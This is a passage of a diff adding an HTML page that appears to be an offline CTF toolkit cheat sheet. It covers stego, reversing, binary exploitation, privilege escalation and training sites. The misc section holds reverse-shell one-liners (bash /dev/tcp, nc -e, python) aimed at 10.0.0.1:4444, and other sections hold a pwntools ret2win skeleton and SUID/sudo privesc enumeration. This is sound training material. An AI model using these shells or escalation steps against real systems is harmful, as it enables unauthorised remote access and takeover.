+tshark -r cap.pcap -z follow,tcp,ascii,0</code></pre>
+    </div>
+    <div class="card" data-k="memory volatility imageinfo pslist filescan cmdline dump">
+      <h3>Memory (volatility)</h3>
+      <pre><code>vol.py -f mem.raw imageinfo
+vol.py -f mem.raw --profile=&lt;P&gt; pslist
+vol.py -f mem.raw --profile=&lt;P&gt; filescan | grep -i flag
+vol.py -f mem.raw --profile=&lt;P&gt; cmdline</code></pre>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 5 STEGO ========== -->
+<section id="stego" data-cat="Steganography steghide zsteg stegsolve spectrogram audio lsb aperisolve">
+  <div class="sh"><span class="n">05</span><h2>Steganography</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="stego arsenal steghide zsteg stegsolve stegseek outguess stegextract aperisolve sonic visualiser stegsnow wavsteg tools">
+      <h3>Arsenal</h3>
+      <table>
+        <tr><th>Tool</th><th>Does</th><th>Get</th></tr>
+        <tr><td><b>zsteg</b></td><td>PNG/BMP LSB stego — hugely common in CTF</td><td><span class="b gem">gem</span></td></tr>
+        <tr><td><b>steghide</b></td><td>hide/extract in JPG/WAV/BMP (passphrase)</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>stegseek</b></td><td>brute steghide passphrase vs rockyou (fast)</td><td><span class="b aur">AUR</span><span class="b git">git</span></td></tr>
+        <tr><td><b>Stegsolve</b></td><td>GUI bit-plane / channel / XOR browser (Java)</td><td><span class="b git">git</span><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>outguess</b></td><td>alternative JPEG stego extract</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>aperisolve</b></td><td>runs zsteg+steghide+binwalk+planes at once</td><td><span class="b web">web</span><span class="b git">git</span></td></tr>
+        <tr><td><b>Sonic Visualiser / Audacity</b></td><td>audio spectrogram (text hidden in sound)</td><td><span class="b apt">apt</span><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>stegsnow</b></td><td>whitespace/zero-width text stego</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+      </table>
+    </div>
+    <div class="card wide" data-k="image stego commands steghide zsteg stegseek binwalk lsb bit plane">
+      <h3>Image stego</h3>
+      <pre><code>file img ; exiftool img ; strings img   <span class="cmt"># obvious 3</span>
+binwalk img                            <span class="cmt"># appended archive? (common)</span>
+steghide extract -sf image.jpg         <span class="cmt"># try blank pass</span>
+zsteg -a image.png                     <span class="cmt"># all LSB methods</span>
+stegseek image.jpg rockyou.txt         <span class="cmt"># brute pass</span>
+stegsolve                              <span class="cmt"># GUI bit-planes</span></code></pre>
+      <div class="callout"><b>Audio?</b> Open in Sonic Visualiser → add a <b>spectrogram</b> layer — flags are often drawn into the frequency spectrum.</div>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 6 REV ========== -->
+<section id="rev" data-cat="Reverse engineering ghidra radare2 angr frida apktool dnspy jadx decompile">
+  <div class="sh"><span class="n">06</span><h2>Reverse Engineering</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="rev arsenal ghidra ida binary ninja radare2 rizin cutter gdb pwndbg gef peda angr frida apktool jadx dnspy ilspy jd-gui uncompyle6 z3 upx hopper tools">
+      <h3>Arsenal</h3>
+      <table>
+        <tr><th>Tool</th><th>Does</th><th>Get</th></tr>
+        <tr><td><b>Ghidra</b></td><td>free decompiler — reads binary back to C. Primary tool.</td><td><span class="b apt">apt</span><span class="b aur">AUR</span><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>IDA Free / Binary Ninja</b></td><td>disassembler/decompiler (commercial, free tiers)</td><td><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>radare2 / rizin + Cutter</b></td><td>CLI + GUI reverse platform</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>gdb + pwndbg/gef/peda</b></td><td>dynamic debugging with CTF plugins</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+        <tr><td><b>angr</b></td><td>symbolic execution — auto-solves input checks</td><td><span class="b pip">pip</span></td></tr>
+        <tr><td><b>Frida</b></td><td>runtime instrumentation/hooking (incl. mobile)</td><td><span class="b pip">pip</span></td></tr>
+        <tr><td><b>apktool / jadx</b></td><td>Android APK decompile to smali/Java</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>dnSpy / ILSpy</b></td><td>.NET → full C# source</td><td><span class="b gui">GUI</span></td></tr>
+        <tr><td><b>jd-gui / procyon</b></td><td>Java .jar → source</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+        <tr><td><b>uncompyle6 / decompyle3</b></td><td>Python .pyc → source; <code>pyinstxtractor</code> for EXE</td><td><span class="b pip">pip</span></td></tr>
+        <tr><td><b>z3</b></td><td>constraint solver for keygen-style checks</td><td><span class="b pip">pip</span></td></tr>
+        <tr><td><b>upx</b></td><td>unpack UPX-packed binaries (<code>upx -d</code>)</td><td><span class="b apt">apt</span><span class="b arch">pac</span></td></tr>
+      </table>
+    </div>
+    <div class="card" data-k="rev first look strings ltrace strace run strcmp leak">
+      <h3>First look</h3>
+      <pre><code>file bin ; strings -n 6 bin   <span class="cmt"># often leaks it</span>
+./bin
+ltrace ./bin                  <span class="cmt"># strcmp leaks compares!</span>
+strace ./bin</code></pre>
+    </div>
+    <div class="card" data-k="disassemble radare2 r2 afl pdf main gdb ghidra workflow">
+      <h3>Disassemble</h3>
+      <pre><code><span class="cmt"># Ghidra: load → decompile → read main</span>
+r2 -A bin    <span class="cmt"># afl ; pdf @ main ; s main; VV</span>
+gdb ./bin    <span class="cmt"># break main; run; x/20i $pc</span>
+<span class="cmt"># auto-solve a check:</span>
+<span class="cmt"># angr → find=success addr, avoid=fail addr</span></code></pre>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 7 PWN ========== -->
+<section id="pwn" data-cat="Binary exploitation pwn overflow rop ret2libc format string pwntools checksec one_gadget">
+  <div class="sh"><span class="n">07</span><h2>Binary Exploitation</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="pwn arsenal pwntools ropgadget ropper one_gadget pwndbg gef peda checksec libc-database qira metasploit tools">
+      <h3>Arsenal</h3>
+      <table>
+        <tr><th>Tool</th><th>Does</th><th>Get</th></tr>
+        <tr><td><b>pwntools</b></td><td>Python exploit framework — the standard</td><td><span class="b pip">pip</span></td></tr>
+        <tr><td><b>pwndbg / gef / peda</b></td><td>gdb plugins built for exploitation</td><td><span class="b git">git</span></td></tr>
+        <tr><td><b>ROPgadget / Ropper</b></td><td>find ROP gadgets in a binary</td><td><span class="b pip">pip</span></td></tr>
+        <tr><td><b>one_gadget</b></td><td>find single-shot <code>execve("/bin/sh")</code> in libc</td><td><span class="b gem">gem</span></td></tr>
+        <tr><td><b>checksec</b></td><td>show RELRO/Canary/NX/PIE</td><td><span class="b apt">apt</span><span class="b pip">pip</span></td></tr>
+        <tr><td><b>libc-database</b></td><td>ID libc version from a leak, get offsets</td><td><span class="b git">git</span></td></tr>
+        <tr><td><b>Metasploit</b></td><td><i>exploitation</i> of a found CVE/service (not web recon)</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+      </table>
+    </div>
+    <div class="card" data-k="checksec triage relro canary nx pie">
+      <h3>Triage</h3>
+      <pre><code>file bin ; checksec --file=bin
+<span class="cmt"># RELRO/Canary/NX/PIE pick the technique</span>
+strings bin | grep -i flag</code></pre>
+    </div>
+    <div class="card wide" data-k="pwntools skeleton remote process cyclic offset ret2win flat payload">
+      <h3>pwntools skeleton</h3>
+      <pre><code>from pwn import *
+elf = context.binary = ELF('./bin')
+p = remote('host', 1337)          <span class="cmt"># or process('./bin')</span>
+offset = cyclic_find(0x6161616c)  <span class="cmt"># from gdb crash</span>
+payload = flat({offset: elf.sym['win']})   <span class="cmt"># ret2win</span>
+p.sendline(payload); p.interactive()</code></pre>
+    </div>
+    <div class="card" data-k="technique overflow format string ret2libc rop gadget">
+      <h3>Technique by bug</h3>
+      <table>
+        <tr><td>Overflow</td><td>offset → overwrite ret → <code>win()</code></td></tr>
+        <tr><td>Format str</td><td><code>%p %p</code> leak; <code>%n</code> write</td></tr>
+        <tr><td>ret2libc</td><td>leak libc → <code>system("/bin/sh")</code></td></tr>
+        <tr><td>ROP</td><td><code>ROPgadget --binary bin</code></td></tr>
+      </table>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 8 PRIVESC ========== -->
+<section id="privesc" data-cat="Privilege escalation linux windows sudo suid gtfobins linpeas pspy kernel shell">
+  <div class="sh"><span class="n">08</span><h2>Privilege Escalation</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="privesc arsenal linpeas winpeas peass gtfobins linenum pspy beroot watson searchsploit tools">
+      <h3>Arsenal</h3>
+      <table>
+        <tr><th>Tool</th><th>Does</th><th>Get</th></tr>
+        <tr><td><b>linpeas / winpeas</b> (PEASS-ng)</td><td>auto-enumerate every privesc vector, colour-coded</td><td><span class="b git">git</span></td></tr>
+        <tr><td><b>GTFOBins</b></td><td>for any SUID/sudo binary → the exact escape</td><td><span class="b web">web</span><span class="b git">git</span></td></tr>
+        <tr><td><b>pspy</b></td><td>watch processes/cron without root</td><td><span class="b git">git</span></td></tr>
+        <tr><td><b>LinEnum</b></td><td>classic linux enum script</td><td><span class="b git">git</span></td></tr>
+        <tr><td><b>searchsploit</b></td><td>offline exploit-db — kernel &amp; service exploits</td><td><span class="b apt">apt</span><span class="b aur">AUR</span></td></tr>
+      </table>
+    </div>
+    <div class="card wide" data-k="linux privesc sudo -l suid linpeas gtfobins cron capabilities kernel">
+      <h3>Linux</h3>
+      <pre><code>id ; sudo -l                            <span class="cmt"># #1 quick win → GTFOBins</span>
+./linpeas.sh                            <span class="cmt"># read RED/YELLOW</span>
+find / -perm -4000 -type f 2&gt;/dev/null  <span class="cmt"># SUID → GTFOBins</span>
+getcap -r / 2&gt;/dev/null                 <span class="cmt"># capabilities</span>
+cat /etc/crontab ; ls -la /etc/cron.*
+uname -a                                <span class="cmt"># → searchsploit linux kernel &lt;ver&gt;</span></code></pre>
+    </div>
+    <div class="card" data-k="windows privesc whoami priv winpeas seimpersonate potato unquoted">
+      <h3>Windows</h3>
+      <pre><code>whoami /priv   <span class="cmt"># SeImpersonate → Potato</span>
+winpeas.exe
+<span class="cmt"># unquoted service paths,</span>
+<span class="cmt"># AlwaysInstallElevated, stored creds</span></code></pre>
+    </div>
+    <div class="card" data-k="shell stabilize upgrade pty tty interactive">
+      <h3>Stabilize a shell</h3>
+      <pre><code>python3 -c 'import pty;pty.spawn("/bin/bash")'
+<span class="cmt"># Ctrl-Z; stty raw -echo; fg; export TERM=xterm</span></code></pre>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 9 MISC ========== -->
+<section id="misc" data-cat="Misc reverse shell encoding grep transfer osint">
+  <div class="sh"><span class="n">09</span><h2>Misc / Quick Ref</h2></div>
+  <div class="grid">
+    <div class="card wide" data-k="reverse shell bash nc python listener netcat dev tcp">
+      <h3>Reverse shells <span class="tag">listener: nc -lvnp 4444</span></h3>
+      <pre><code>bash -i &gt;&amp; /dev/tcp/10.0.0.1/4444 0&gt;&amp;1
+nc -e /bin/sh 10.0.0.1 4444
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.1",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];subprocess.call(["/bin/sh"])'</code></pre>
+    </div>
+    <div class="card" data-k="encoding order base64 hex url rot base32 morse brainfuck cyberchef magic">
+      <h3>Encoding try-order</h3>
+      <p>base64 → hex → URL → ROT13/47 → base32 → binary → decimal → base58/85 → Morse → brainfuck. CyberChef <b>"Magic"</b> automates it offline.</p>
+    </div>
+    <div class="card" data-k="grep flag find search strings recursive">
+      <h3>Grep for the flag</h3>
+      <pre><code>grep -rniE 'flag\{|ctf\{|picoctf\{' . 2&gt;/dev/null
+strings -n 6 file | grep -iE 'flag|ctf\{'</code></pre>
+    </div>
+    <div class="card" data-k="file transfer http server wget nc send receive">
+      <h3>File transfer</h3>
+      <pre><code>python3 -m http.server 8000
+wget http://YOUR_IP:8000/linpeas.sh
+nc -lvnp 9001 &gt; f   <span class="cmt"># recv ; nc IP 9001 &lt; f send</span></code></pre>
+    </div>
+  </div>
+</section>
+
+<!-- ========== 10 PRACTICE ========== -->
+<section id="practice" data-cat="Practice wargames training picoctf overthewire hackthebox pwnable cryptohack rootme">
+  <div class="sh"><span class="n">10</span><h2>Practice Grounds</h2><span class="d">sharpen before / after</span></div>
+  <div class="grid">
+    <div class="card wide" data-k="wargames picoctf overthewire hackthebox pwnable rootme cryptohack reversingkr crackmes vulnhub tryhackme practice training sites">
+      <h3>Where to train (from awesome-ctf)</h3>
+      <table>
+        <tr><th>Site</th><th>Best for</th></tr>
+        <tr><td><b>picoCTF</b></td><td>beginner, all categories, always-on</td></tr>
+        <tr><td><b>OverTheWire</b> (Bandit→)</td><td>linux + fundamentals, wargame ladder</td></tr>
+        <tr><td><b>HackTheBox / TryHackMe</b></td><td>realistic boxes, web + privesc</td></tr>
+        <tr><td><b>pwnable.kr / pwnable.tw</b></td><td>binary exploitation</td></tr>
+        <tr><td><b>Reversing.kr / crackmes.one</b></td><td>reverse engineering</td></tr>
+        <tr><td><b>CryptoHack</b></td><td>modern crypto, excellent</td></tr>
+        <tr><td><b>Root-Me</b></td><td>huge mixed challenge bank</td></tr>
+        <tr><td><b>VulnHub</b></td><td>downloadable vulnerable VMs (offline practice!)</td></tr>
+      </table>
+      <div class="callout">Internet blocked at the venue? Grab a few <b>VulnHub</b> VMs now — they run fully offline in VirtualBox for last-minute practice.</div>
+    </div>
+  </div>
+</section>
+
+<div id="empty">No matches — try a shorter term (e.g. <kbd>sqlmap</kbd>, <kbd>ghidra</kbd>, <kbd>arch</kbd>, <kbd>rsa</kbd>).</div>
+</main>
+    </div><!-- /content -->
+  </div><!-- /shell -->
+</div><!-- /app -->
+
+<div id="run">
+  <div id="runbar"><b id="runttl">output</b><span id="runsub"></span>
+    <span class="x" id="runclose">close</span></div>
+  <pre id="term"></pre>
+</div>
+
+
+<footer>
+  Offline CTF toolkit · runs on Kali (apt) &amp; Omarchy/Arch (pacman + AUR + BlackArch) ·
+  catalog folded in from <code>zardus/awesome-ctf</code> · companion scripts <code>setup.sh</code> + <code>recon.sh</code> ·
+  <kbd>/</kbd> search · <kbd>Esc</kbd> clear.
+  <b class="warn">Only test systems you're authorised to.</b>
+</footer>
+
+<script>
+(function(){
+  var secs=[].slice.call(document.querySelectorAll('section'));
+  var nav=document.getElementById('nav');
+  function svg(p){return '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">'+p+'</svg>';}
+  var ICONS={
+    how:svg('<path d="M2 3h6a4 4 0 0 1 4 4v14a3 3 0 0 0-3-3H2z"/><path d="M22 3h-6a4 4 0 0 0-4 4v14a3 3 0 0 1 3-3h7z"/>'),
+    setup:svg('<path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/>'),
+    method:svg('<circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/>'),
+    web:svg('<circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/>'),
+    crypto:svg('<rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/>'),
+    forensics:svg('<circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/>'),
+    stego:svg('<rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><polyline points="21 15 16 10 5 21"/>'),
+    rev:svg('<rect x="4" y="4" width="16" height="16" rx="2"/><rect x="9" y="9" width="6" height="6"/><path d="M9 1v3M15 1v3M9 20v3M15 20v3M20 9h3M20 14h3M1 9h3M1 14h3"/>'),
+    pwn:svg('<polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/>'),
+    privesc:svg('<path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>'),
+    misc:svg('<rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/>'),
+    practice:svg('<circle cx="12" cy="8" r="7"/><polyline points="8.21 13.89 7 23 12 20 17 23 15.79 13.88"/>')
+  };
+  var DFLT=svg('<circle cx="12" cy="12" r="9"/>'), links={};
+  secs.forEach(function(s){
+    var h=s.querySelector('h2'); if(!h)return;
+    var a=document.createElement('a'); a.href='#'+s.id;
+    a.innerHTML='<span class="ico">'+(ICONS[s.id]||DFLT)+'</span><span>'+h.textContent+'</span>';
+    nav.appendChild(a); links[s.id]=a;
+  });
+  if(secs[0]) links[secs[0].id].classList.add('active');   // highlight first at top; observer updates on scroll
+  if('IntersectionObserver' in window){
+    var io=new IntersectionObserver(function(es){
+      es.forEach(function(e){ if(e.isIntersecting){
+        for(var k in links) links[k].classList.toggle('active', k===e.target.id);
+      }});
+    },{rootMargin:'-8% 0px -82% 0px',threshold:0});
+    secs.forEach(function(s){ io.observe(s); });
+  }
+  var cards=[].slice.call(document.querySelectorAll('.card'));
+  var q=document.getElementById('q'), count=document.getElementById('count'), empty=document.getElementById('empty');
+  cards.forEach(function(c){ c._txt=((c.getAttribute('data-k')||'')+' '+c.textContent).toLowerCase(); });
+  function tally(){count.textContent=cards.length+' cards';} tally();
+  function filter(){
+    var term=q.value.trim().toLowerCase(), shown=0;
+    if(!term){cards.forEach(function(c){c.classList.remove('nohit')});
+      secs.forEach(function(s){s.classList.remove('nohit')});empty.style.display='none';tally();return;}
+    var words=term.split(/\s+/);
+    cards.forEach(function(c){var hit=words.every(function(w){return c._txt.indexOf(w)>-1});
+      c.classList.toggle('nohit',!hit); if(hit)shown++;});
+    secs.forEach(function(s){
+      var vis=s.querySelectorAll('.card:not(.nohit)').length;
+      var catHit=words.every(function(w){return (s.getAttribute('data-cat')||'').toLowerCase().indexOf(w)>-1;});
+      if(catHit){s.classList.remove('nohit');
+        s.querySelectorAll('.card').forEach(function(c){c.classList.remove('nohit')});
+        shown+=s.querySelectorAll('.card').length;
+      } else { s.classList.toggle('nohit',vis===0); }
+    });
+    empty.style.display=shown?'none':'block';
+    count.textContent=shown+' match'+(shown===1?'':'es');
+  }
+  q.addEventListener('input',filter);
+  document.addEventListener('keydown',function(e){
+    if(e.key==='/'&&document.activeElement!==q){e.preventDefault();q.focus();}
+    if(e.key==='Escape'){q.value='';filter();q.blur();}
+  });
+  document.querySelectorAll('pre').forEach(function(pre){
+    var b=document.createElement('button'); b.className='cp'; b.textContent='copy';
+    b.addEventListener('click',function(){
+      var t=pre.querySelector('code').innerText;
+      navigator.clipboard.writeText(t).then(function(){
+        b.textContent='✓';b.classList.add('ok');
+        setTimeout(function(){b.textContent='copy';b.classList.remove('ok')},1200);
+      },function(){
+        var r=document.createRange();r.selectNodeContents(pre.querySelector('code'));
+        var sel=getSelection();sel.removeAllRanges();sel.addRange(r);
+        try{document.execCommand('copy');b.textContent='✓';setTimeout(function(){b.textContent='copy'},1200);}catch(_){}
+        sel.removeAllRanges();
+      });
+    });
+    pre.appendChild(b);
+  });
+})();
+
+/* ---- target: auto-detect host vs file, fill commands, run live ---- */
+(function(){
+  var TOKEN = window.CTFKIT_TOKEN||"";
+  var SERVED = TOKEN.indexOf("CTFKIT_TOKEN")<0;   // false when opened as a plain file
+  var tgt=document.getElementById('tgt'), modeEl=document.getElementById('mode'),
+      hint=document.getElementById('tgthint');
+  var btns=[].slice.call(document.querySelectorAll('.rb'));
+  var codes=[].slice.call(document.querySelectorAll('pre code'));
+  codes.forEach(function(c){ c._orig=c.textContent; });
+
+  // file extensions that mean "this is a challenge file, not a web target"
+  var FILE_EXT=/\.(png|jpe?g|gif|bmp|webp|tiff?|svg|wav|mp3|flac|ogg|aiff?|zip|7z|rar|tar|t?gz|bz2|xz|pcap|pcapng|cap|bin|dat|elf|exe|dll|so|o|jar|apk|ipa|class|pyc|pdf|docx?|xlsx?|pptx?|txt|log|md|csv|json|xml|html?|js|raw|mem|img|dd|iso|dmp|vmem|hex|b64|enc|pem|key|sig|gpg)$/i;
+
+  // -> 'host' (recon), 'file' (triage), or '' (can't tell from a bare word)
+  function detect(v){
+    v=v.trim(); if(!v) return '';
+    if(/^https?:\/\//i.test(v)) return 'host';
+    if(/^(\/|\.\/|\.\.\/|~)/.test(v)) return 'file';            // explicit path
+    if(FILE_EXT.test(v)) return 'file';                         // known file type
+    if(/^\d{1,3}(\.\d{1,3}){3}(:\d+)?$/.test(v)) return 'host'; // IPv4[:port]
+    if(/[a-z0-9-]+\.[a-z]{2,}(:\d+)?(\/|$)/i.test(v)) return 'host'; // dotted hostname
+    if(/:\d+$/.test(v)) return 'host';                          // host:port
+    if(/\//.test(v)) return 'file';                             // has a slash, no TLD
+    return '';
+  }
+  function parts(v){
+    v=v.trim();
+    var url=/^https?:\/\//i.test(v)?v:'http://'+v;
+    var host=url.replace(/^https?:\/\//i,'').replace(/\/.*$/,'').replace(/:.*$/,'');
+    return {host:host, url:url.replace(/\/$/,'')};
+  }
+
+  function update(){
+    var v=tgt.value.trim(), m=detect(v);
+    // mode badge
+    modeEl.className='mode'+(m?' '+m:'');
+    modeEl.textContent = m==='host' ? 'host → recon' : m==='file' ? 'file → triage' : '—';
+    // light up only the matching button(s)
+    btns.forEach(function(b){
+      var isRecon=b.getAttribute('data-cmd')==='recon';
+      b.classList.toggle('go', (m==='host'&&isRecon)||(m==='file'&&!isRecon));
+    });
+    // hint line
+    if(m==='host') hint.innerHTML='&rarr; <b class="host">recon.sh</b> scans this host &mdash; subdomains, ports, web content, nuclei, SQLi. <b class="host">quick</b> skips the slow steps.';
+    else if(m==='file') hint.innerHTML='&rarr; <b class="file">triage.sh</b> opens this file/dir &mdash; strings, metadata, binwalk, carve, stego, flag-grep. (path is relative to the kit folder, or absolute)';
+    else if(v) hint.textContent='can’t tell host from file — add a scheme (http://…), an extension (.png), or a path (./…); any ▶ button still works';
+    else hint.textContent='type a target — it fills into every command below, and the matching ▶ button runs it';
+    // fill commands with a host target; a file path would mangle the web commands, so skip it there
+    codes.forEach(function(c){
+      if(!v || m==='file'){ c.textContent=c._orig; return; }
+      var p=parts(v);
+      // shortcut: literal "target" substitution; the FUZZ.target.htb vhost line reads oddly, fix by hand.
+      c.textContent=c._orig.replace(/https?:\/\/target/g,p.url).replace(/\btarget\b/g,p.host);
+    });
+  }
+  tgt.addEventListener('input', update);
+  tgt.addEventListener('keydown', function(e){
+    if(e.key!=='Enter') return;
+    var m=detect(tgt.value);
+    if(m==='host') run('recon',false); else if(m==='file') run('triage',false);
+  });
+
+  // live runner
+  var pane=document.getElementById('run'), term=document.getElementById('term');
+  var ttl=document.getElementById('runttl'), sub=document.getElementById('runsub');
+  document.getElementById('runclose').onclick=function(){ pane.classList.remove('on'); };
+
+  async function run(cmd, quick){
+    var t=tgt.value.trim();
+    if(!t){ tgt.focus(); tgt.style.borderColor='var(--red)';
+      setTimeout(function(){tgt.style.borderColor='';},1000); return; }
+    pane.classList.add('on'); term.textContent='';
+    if(!SERVED){
+      term.textContent='The ▶ Run buttons need the local runner. In the kit folder:\n\n'+
+        '    ./server.py\n\nthen open the http://127.0.0.1:8777/?token=… URL it prints.\n'+
+        '(Opened as a plain file the page still fills your target into every command, to copy.)';
+      sub.textContent='· not running (no server)'; return;
+    }
+    ttl.textContent=cmd+(quick?' -q':''); sub.textContent='· '+t+' · running…';
+    var u='/run?token='+encodeURIComponent(TOKEN)+'&cmd='+cmd+
+          '&target='+encodeURIComponent(t)+(quick?'&quick=1':'');
+    try{
+      var resp=await fetch(u);
+      if(!resp.ok){ term.textContent='[server] '+resp.status+' '+resp.statusText; sub.textContent='· error'; return; }
+      var rd=resp.body.getReader(), dec=new TextDecoder();
+      for(;;){ var r=await rd.read(); if(r.done)break;
+        term.textContent+=dec.decode(r.value,{stream:true}); term.scrollTop=term.scrollHeight; }
+      sub.textContent='· '+t+' · done';
+    }catch(e){ term.textContent+='\n[connection lost] '+e; sub.textContent='· error'; }
+  }
+  btns.forEach(function(b){
+    if(!SERVED) b.title='needs server.py (see output pane)';
+    b.onclick=function(){ run(b.getAttribute('data-cmd'), b.getAttribute('data-quick')==='1'); };
+  });
+  update();
+})();
+</script>
+</body>
+</html>
